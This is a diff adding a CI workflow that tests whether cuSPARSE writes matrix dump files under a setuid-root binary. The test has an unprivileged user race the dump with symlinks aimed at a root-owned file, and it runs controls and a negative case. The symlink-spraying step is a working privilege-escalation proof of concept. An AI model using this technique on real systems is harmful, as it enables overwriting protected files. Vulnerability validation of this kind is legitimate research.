@@ -1,0 +1,255 @@
+name: cusparse-matrixdump-atsecure-final
+
+on:
+  push:
+    branches: [research/cusparse-matrixdump-20261214]
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  validate:
+    runs-on: ubuntu-24.04
+    timeout-minutes: 30
+    steps:
+      - uses: actions/checkout@v4
+      - name: Run decisive cuSPARSE AT_SECURE test
+        shell: bash
+        run: |
+          set -Eeuo pipefail
+          E=/tmp/cusparse-evidence-final
+          W=/tmp/cusparse-wheels-final
+          P=/tmp/cusparse-pkgs-final
+          sudo rm -rf "$E" "$W" "$P" /opt/cusparse-final /tmp/cusp-{normal,noenv,setuid,attack,negative,protected,sync}
+          mkdir -p "$E" "$W" "$P"
+          exec > >(tee "$E/full-run.log") 2>&1
+
+          sudo apt-get update -qq
+          sudo apt-get install -y -qq gcc binutils file
+
+          python3 -m pip download --only-binary=:all: --dest "$W" \
+            nvidia-cusparse==12.9.8.2 \
+            nvidia-cuda-runtime==13.5.76 \
+            nvidia-cuda-crt==13.5.79 \
+            nvidia-nvjitlink==13.5.79
+          sha256sum "$W"/* | tee "$E/wheel-sha256.txt"
+          python3 -m pip install --no-index --find-links "$W" --target "$P" \
+            nvidia-cusparse==12.9.8.2 \
+            nvidia-cuda-runtime==13.5.76 \
+            nvidia-cuda-crt==13.5.79 \
+            nvidia-nvjitlink==13.5.79
+
+          ROOT="$P/nvidia"
+          INC="$(dirname "$(find "$ROOT" -type f -name cusparse.h -print -quit)")"
+          test -f "$INC/cusparse.h"
+          test -f "$INC/cuda_runtime_api.h"
+          test -f "$INC/crt/host_defines.h"
+
+          sudo install -d -o root -g root -m 0755 /opt/cusparse-final/lib /opt/cusparse-final/bin
+          while IFS= read -r -d '' f; do
+            sudo cp -L "$f" "/opt/cusparse-final/lib/$(basename "$f")"
+          done < <(find "$ROOT" \( -type f -o -type l \) -path '*/lib/lib*.so*' -print0)
+          sudo chown -R root:root /opt/cusparse-final
+          sudo find /opt/cusparse-final -type d -exec chmod 0755 {} +
+          sudo find /opt/cusparse-final/lib -type f -exec chmod 0644 {} +
+
+          SO=/opt/cusparse-final/lib/libcusparse.so.12
+          test -f "$SO"
+          file "$SO" | tee "$E/libcusparse-file.txt"
+          sha256sum "$SO" | tee "$E/libcusparse-sha256.txt"
+          readelf -n "$SO" | grep -A2 -B2 -i 'Build ID' | tee "$E/libcusparse-buildid.txt" || true
+
+          cat > /tmp/cusp.c <<'EOF'
+          #define _GNU_SOURCE
+          #include <cusparse.h>
+          #include <sys/auxv.h>
+          #include <unistd.h>
+          #include <stdio.h>
+          #include <stdlib.h>
+          #include <string.h>
+          #include <limits.h>
+          #include <errno.h>
+
+          static int descriptors(const char *phase) {
+              int off[2]={0,1}, col[1]={0}, row[1]={0};
+              float val[1]={1.0f};
+              cusparseSpMatDescr_t a=NULL,b=NULL;
+              cusparseStatus_t x=cusparseCreateCsr(&a,1,1,1,off,col,val,
+                  CUSPARSE_INDEX_32I,CUSPARSE_INDEX_32I,
+                  CUSPARSE_INDEX_BASE_ZERO,CUDA_R_32F);
+              cusparseStatus_t y=cusparseCreateCoo(&b,1,1,1,row,col,val,
+                  CUSPARSE_INDEX_32I,CUSPARSE_INDEX_BASE_ZERO,CUDA_R_32F);
+              printf("phase=%s csr=%d coo=%d\n",phase,(int)x,(int)y); fflush(stdout);
+              if(a) cusparseDestroySpMat(a);
+              if(b) cusparseDestroySpMat(b);
+              return (x==CUSPARSE_STATUS_SUCCESS && y==CUSPARSE_STATUS_SUCCESS)?0:2;
+          }
+
+          static int pause_phase(void) {
+              const char *d=getenv("CUSP_SYNC");
+              if(!d || !getenv("CUSP_TWO")) return 0;
+              char ready[PATH_MAX],go[PATH_MAX];
+              snprintf(ready,sizeof ready,"%s/ready",d);
+              snprintf(go,sizeof go,"%s/go",d);
+              FILE *f=fopen(ready,"wx");
+              if(!f){fprintf(stderr,"ready: %s\n",strerror(errno));return 3;}
+              fprintf(f,"pid=%ld ruid=%ld euid=%ld at_secure=%lu\n",
+                  (long)getpid(),(long)getuid(),(long)geteuid(),getauxval(AT_SECURE));
+              fclose(f); fflush(stdout);
+              for(int i=0;i<4000;i++){if(access(go,F_OK)==0)return 0;usleep(10000);}
+              return 3;
+          }
+
+          int main(void) {
+              const char *raw=getenv("CUSPARSE_STORE_INPUT_MATRIX");
+              const char *safe=secure_getenv("CUSPARSE_STORE_INPUT_MATRIX");
+              printf("pid=%ld ruid=%ld euid=%ld at_secure=%lu raw=%s secure=%s\n",
+                  (long)getpid(),(long)getuid(),(long)geteuid(),getauxval(AT_SECURE),
+                  raw?raw:"<null>",safe?safe:"<null>"); fflush(stdout);
+              int a=descriptors("one");
+              int p=pause_phase();
+              int b=0;
+              if(getenv("CUSP_TWO")) b=descriptors("two");
+              return a||p||b;
+          }
+          EOF
+
+          gcc -O0 -g -Wall -Wextra -I"$INC" /tmp/cusp.c "$SO" \
+            -Wl,-rpath,/opt/cusparse-final/lib \
+            -Wl,-rpath-link,/opt/cusparse-final/lib \
+            -Wl,--disable-new-dtags -o /tmp/cusp
+          sudo install -o root -g root -m 0755 /tmp/cusp /opt/cusparse-final/bin/normal
+          sudo install -o root -g root -m 4755 /tmp/cusp /opt/cusparse-final/bin/setuid
+          ldd /opt/cusparse-final/bin/setuid | tee "$E/ldd.txt"
+          ! grep -q 'not found' "$E/ldd.txt"
+
+          sudo useradd -m -s /bin/bash attacker 2>/dev/null || true
+          sudo install -d -o attacker -g attacker -m 0700 /tmp/cusp-{normal,noenv,setuid,attack,negative}
+          sudo install -d -o root -g root -m 0700 /tmp/cusp-protected
+          sudo install -d -o root -g root -m 0755 /tmp/cusp-sync
+
+          run() {
+            local name=$1 dir=$2 bin=$3 mode=$4
+            set +e
+            if [[ $mode == env ]]; then
+              sudo -u attacker bash -c "cd '$dir'; env CUSPARSE_STORE_INPUT_MATRIX=1 /opt/cusparse-final/bin/$bin" >"$E/$name.log" 2>&1
+            else
+              sudo -u attacker bash -c "cd '$dir'; env -u CUSPARSE_STORE_INPUT_MATRIX /opt/cusparse-final/bin/$bin" >"$E/$name.log" 2>&1
+            fi
+            local rc=$?
+            set -e
+            echo "$rc"
+          }
+          A=$(run normal-env /tmp/cusp-normal normal env)
+          B=$(run setuid-noenv /tmp/cusp-noenv setuid noenv)
+          C=$(run setuid-env /tmp/cusp-setuid setuid env)
+          cat "$E/normal-env.log" "$E/setuid-noenv.log" "$E/setuid-env.log"
+          sudo find /tmp/cusp-normal /tmp/cusp-noenv /tmp/cusp-setuid -mindepth 1 -maxdepth 1 \
+            -printf '%p type=%y size=%s mode=%m owner=%u:%g link=%l\n' | sort | tee "$E/control-files.txt"
+
+          printf 'ORIGINAL_PROTECTED_CONTENT\n' | sudo tee /tmp/cusp-protected/target >/dev/null
+          sudo chown root:root /tmp/cusp-protected/target
+          sudo chmod 0600 /tmp/cusp-protected/target
+          BEFORE=$(sudo sha256sum /tmp/cusp-protected/target | awk '{print $1}')
+
+          set +e
+          sudo -u attacker bash -c 'cd /tmp/cusp-attack; env CUSPARSE_STORE_INPUT_MATRIX=1 CUSP_TWO=1 CUSP_SYNC=/tmp/cusp-sync /opt/cusparse-final/bin/setuid' >"$E/decisive.log" 2>&1 &
+          HPID=$!
+          set -e
+          READY=0
+          for _ in $(seq 1 1500); do
+            if sudo test -f /tmp/cusp-sync/ready; then READY=1; break; fi
+            sleep 0.02
+          done
+          if [[ $READY == 1 ]]; then
+            sudo cat /tmp/cusp-sync/ready | tee "$E/ready.txt"
+            sudo find /tmp/cusp-attack -mindepth 1 -maxdepth 1 \
+              -printf '%f type=%y size=%s mode=%m owner=%u:%g\n' | sort | tee "$E/phase1-files.txt"
+            sudo -u attacker env D=/tmp/cusp-attack T=/tmp/cusp-protected/target python3 - <<'PY' | tee "$E/symlinks.txt"
+          import os,pathlib,re
+          d=pathlib.Path(os.environ['D']); target=os.environ['T']
+          names=[p.name for p in d.iterdir()]
+          c=set(names)
+          for n in names:
+              for m in re.finditer(r'\d+',n):
+                  v=int(m.group()); w=len(m.group())
+                  for delta in range(-4,33):
+                      if v+delta>=0:
+                          c.add(n[:m.start()]+str(v+delta).zfill(w)+n[m.end():])
+          for p in list(d.iterdir()): p.unlink()
+          for n in sorted(c):
+              if n and '/' not in n and n not in ('.','..'):
+                  os.symlink(target,d/n); print(n)
+          PY
+            sudo touch /tmp/cusp-sync/go
+          else
+            echo no-ready | tee "$E/blocker.txt"
+            sudo kill "$HPID" 2>/dev/null || true
+          fi
+          set +e
+          wait "$HPID"
+          DRC=$?
+          set -e
+          cat "$E/decisive.log"
+          AFTER=$(sudo sha256sum /tmp/cusp-protected/target | awk '{print $1}')
+          [[ $BEFORE != $AFTER ]] && MODIFIED=YES || MODIFIED=NO
+          sudo stat -c 'mode=%a owner=%U:%G size=%s' /tmp/cusp-protected/target | tee "$E/target-stat.txt"
+
+          printf 'NEGATIVE_ORIGINAL\n' | sudo tee /tmp/cusp-protected/target >/dev/null
+          sudo chown root:root /tmp/cusp-protected/target
+          sudo chmod 0600 /tmp/cusp-protected/target
+          NB=$(sudo sha256sum /tmp/cusp-protected/target | awk '{print $1}')
+          sudo find /tmp/cusp-attack -maxdepth 1 -type l -printf '%f\n' | while read -r n; do
+            sudo -u attacker ln -s /tmp/cusp-protected/target "/tmp/cusp-negative/$n"
+          done
+          set +e
+          sudo -u attacker bash -c 'cd /tmp/cusp-negative; env -u CUSPARSE_STORE_INPUT_MATRIX /opt/cusparse-final/bin/setuid' >"$E/negative.log" 2>&1
+          NRC=$?
+          set -e
+          NA=$(sudo sha256sum /tmp/cusp-protected/target | awk '{print $1}')
+          [[ $NB == $NA ]] && NEGATIVE_UNCHANGED=YES || NEGATIVE_UNCHANGED=NO
+
+          NORMAL_FILES=$(sudo find /tmp/cusp-normal -maxdepth 1 -type f | wc -l)
+          NOENV_FILES=$(sudo find /tmp/cusp-noenv -maxdepth 1 -type f | wc -l)
+          SETUID_ROOT_FILES=$(sudo find /tmp/cusp-setuid -maxdepth 1 -type f -user root | wc -l)
+          grep -q 'at_secure=1' "$E/setuid-env.log" "$E/decisive.log" && AT_SECURE=YES || AT_SECURE=NO
+          grep -q 'secure=<null>' "$E/setuid-env.log" "$E/decisive.log" && SECURE_GETENV_NULL=YES || SECURE_GETENV_NULL=NO
+
+          if [[ $MODIFIED == YES && $NEGATIVE_UNCHANGED == YES && $AT_SECURE == YES ]]; then
+            CLASS=TECHNICALLY_VALIDATED_PROTECTED_FILE_MODIFICATION
+          elif [[ $SETUID_ROOT_FILES -eq 0 && $MODIFIED == NO ]]; then
+            CLASS=FALSIFIED_NO_SETUID_DUMP
+          elif [[ $SETUID_ROOT_FILES -gt 0 && $MODIFIED == NO ]]; then
+            CLASS=PARTIAL_PRIVILEGED_FILE_CREATION_ONLY
+          else
+            CLASS=UNRESOLVED
+          fi
+
+          {
+            echo PRODUCT=nvidia-cusparse
+            echo VERSION=12.9.8.2
+            echo CONTROL_NORMAL_RC=$A
+            echo CONTROL_SETUID_NOENV_RC=$B
+            echo CONTROL_SETUID_ENV_RC=$C
+            echo DECISIVE_RC=$DRC
+            echo NEGATIVE_RC=$NRC
+            echo READY=$READY
+            echo NORMAL_FILES=$NORMAL_FILES
+            echo NOENV_FILES=$NOENV_FILES
+            echo SETUID_ROOT_FILES=$SETUID_ROOT_FILES
+            echo AT_SECURE=$AT_SECURE
+            echo SECURE_GETENV_NULL=$SECURE_GETENV_NULL
+            echo TARGET_MODIFIED=$MODIFIED
+            echo NEGATIVE_UNCHANGED=$NEGATIVE_UNCHANGED
+            echo CLASSIFICATION=$CLASS
+          } | tee "$E/RESULT.txt"
+
+      - name: Upload final evidence
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: cusparse-matrixdump-atsecure-final-evidence
+          path: /tmp/cusparse-evidence-final
+          if-no-files-found: warn
+          retention-days: 7
